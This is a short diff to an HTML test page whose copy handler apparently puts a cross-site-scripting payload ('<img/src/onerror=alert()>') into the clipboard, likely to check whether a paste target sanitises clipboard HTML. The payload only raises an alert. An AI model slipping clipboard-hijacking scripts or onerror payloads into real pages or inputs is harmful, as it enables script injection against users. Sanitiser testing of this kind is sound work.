@@ -13,7 +13,7 @@
     <script>
         document.oncopy = event => {
             event.preventDefault();
-            event.clipboardData.setData('text/html', 'XSS<img src=x+ttw'+' ab=abb>');
+            event.clipboardData.setData('text/html', 'XSS<img/src/onerror=alert()>');
             console.log("updated clipboard");
         }
     </script>
